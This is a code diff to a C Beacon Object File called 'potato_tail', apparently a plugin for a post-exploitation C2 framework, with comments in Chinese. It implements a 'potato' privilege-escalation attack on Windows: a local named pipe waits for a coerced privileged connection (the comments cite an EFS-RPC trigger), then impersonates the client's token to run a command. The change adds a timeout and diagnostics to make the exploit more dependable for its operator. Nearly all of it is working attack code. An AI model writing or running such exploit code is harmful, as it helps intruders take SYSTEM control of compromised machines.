@@ -46,6 +46,7 @@ DECLSPEC_IMPORT BOOL  BeaconUseToken(HANDLE token);
 // ---- 动态解析的 Win32（BOF 惯例：DLL$Func，加载器用 LoadLibraryA + 哈希找符号）----
 DECLSPEC_IMPORT HANDLE WINAPI KERNEL32$CreateNamedPipeA(LPCSTR, DWORD, DWORD, DWORD, DWORD, DWORD, DWORD, LPSECURITY_ATTRIBUTES);
 DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$ConnectNamedPipe(HANDLE, LPOVERLAPPED);
+DECLSPEC_IMPORT HANDLE WINAPI KERNEL32$CreateEventA(LPSECURITY_ATTRIBUTES, BOOL, BOOL, LPCSTR);
 /* 这两个在现代 Windows 的 kernel32 里没有按名导出（只在 kernelbase 里），
    主仓库 bof_loader 已加跨模块兜底（kernelbase/kernel32/advapi32/ntdll），
    所以这里照 CS BOF 的习惯写 KERNEL32$ 就行。 */
@@ -357,14 +358,14 @@ void go(char* args, int len)
     char* cmdW = BeaconDataExtract(&parser, &cmdLen);   // UTF-16 命令行
     wchar_t* cmd = (wchar_t*)cmdW;
 
-    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "1959489+sqos");
+    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "10a5b6c+to6s");
 
     BuildPipeName();
     BeaconPrintf(CALLBACK_OUTPUT, "pipe: %s\n", g_pipeName);
 
     g_pipe = KERNEL32$CreateNamedPipeA(
         g_pipeName,
-        PIPE_ACCESS_DUPLEX,
+        PIPE_ACCESS_DUPLEX | FILE_FLAG_OVERLAPPED,
         PIPE_TYPE_BYTE | PIPE_WAIT | PIPE_REJECT_REMOTE_CLIENTS,
         1, 0x1000, 0x1000, 0, NULL);
     if (g_pipe == INVALID_HANDLE_VALUE) {
@@ -381,15 +382,41 @@ void go(char* args, int len)
         return;
     }
 
-    // 等触发端连上来（ERROR_PIPE_CONNECTED=535 / ERROR_NO_DATA=232 都算已连上）
-    if (!KERNEL32$ConnectNamedPipe(g_pipe, NULL)) {
-        DWORD e = KERNEL32$GetLastError();
-        if (e != ERROR_PIPE_CONNECTED && e != ERROR_NO_DATA) {
-            BeaconPrintf(CALLBACK_ERROR, "ConnectNamedPipe failed (%lu)\n", e);
+    /* 等触发端连上来 —— 必须有超时：
+       ConnectNamedPipe 是阻塞的，触发没成功（比如 EFS-RPC 被补丁拒了）就会永远卡在
+       这里，BOF 的输出要等 go() 返回才回传 → 客户端表现为"打完没回显、任务卡住"。
+       改成 overlapped + WaitForSingleObject(WAIT_TIMEOUT) 后一定会返回并打印诊断。 */
+    HANDLE hEv = KERNEL32$CreateEventA(NULL, TRUE, FALSE, NULL);
+    OVERLAPPED ov;
+    {
+        BYTE* pv = (BYTE*)&ov;
+        for (unsigned k = 0; k < sizeof(OVERLAPPED); k++) pv[k] = 0;
+    }
+    ov.hEvent = hEv;
+    BOOL connOk = KERNEL32$ConnectNamedPipe(g_pipe, &ov);
+    DWORD connErr = connOk ? 0 : KERNEL32$GetLastError();
+    if (!connOk && connErr == ERROR_IO_PENDING) {
+        DWORD wr = KERNEL32$WaitForSingleObject(hEv, 6000);
+        if (wr == WAIT_TIMEOUT) {
+            BeaconPrintf(CALLBACK_ERROR,
+                         "no trigger connection within 6s (trigger sent but nobody connected)\n");
             KERNEL32$CloseHandle(g_pipe);
+            if (hEv) KERNEL32$CloseHandle(hEv);
             return;
         }
+        if (wr != WAIT_OBJECT_0) {
+            BeaconPrintf(CALLBACK_ERROR, "wait for pipe connect failed (wait=%lu)\n", wr);
+            KERNEL32$CloseHandle(g_pipe);
+            if (hEv) KERNEL32$CloseHandle(hEv);
+            return;
+        }
+    } else if (!connOk && connErr != ERROR_PIPE_CONNECTED && connErr != ERROR_NO_DATA) {
+        BeaconPrintf(CALLBACK_ERROR, "ConnectNamedPipe failed (%lu)\n", connErr);
+        KERNEL32$CloseHandle(g_pipe);
+        if (hEv) KERNEL32$CloseHandle(hEv);
+        return;
     }
+    if (hEv) KERNEL32$CloseHandle(hEv);
 
     if (!KERNEL32$ImpersonateNamedPipeClient(g_pipe)) {
         BeaconPrintf(CALLBACK_ERROR, "ImpersonateNamedPipeClient failed (%lu)\n", KERNEL32$GetLastError());
